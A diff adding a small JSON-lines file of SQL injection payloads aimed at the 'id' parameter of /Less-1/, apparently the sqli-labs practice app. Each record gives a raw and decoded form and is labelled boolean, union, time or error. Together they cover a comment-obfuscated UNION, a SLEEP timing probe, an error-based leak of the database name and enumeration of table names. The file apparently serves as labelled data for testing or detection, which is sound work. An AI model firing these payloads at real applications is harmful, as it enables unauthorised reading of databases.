@@ -1,0 +1,6 @@
+{"path": "/Less-1/", "method": "GET", "location": "query", "param": "id", "raw": "1' OR 1=1-- ", "decoded": "1' OR 1=1-- ", "family": "boolean"}
+{"path": "/Less-1/", "method": "GET", "location": "query", "param": "id", "raw": "0' UNION SELECT 1,2,3-- ", "decoded": "0' UNION SELECT 1,2,3-- ", "family": "union"}
+{"path": "/Less-1/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND SLEEP(2)-- ", "decoded": "1' AND SLEEP(2)-- ", "family": "time"}
+{"path": "/Less-1/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
+{"path": "/Less-1/", "method": "GET", "location": "query", "param": "id", "raw": "1' UNION/**/SELECT/**/1,2,3-- ", "decoded": "1' UNION SELECT 1,2,3-- ", "family": "union"}
+{"path": "/Less-1/", "method": "GET", "location": "query", "param": "id", "raw": "-1' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables-- ", "decoded": "-1' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables-- ", "family": "union"}
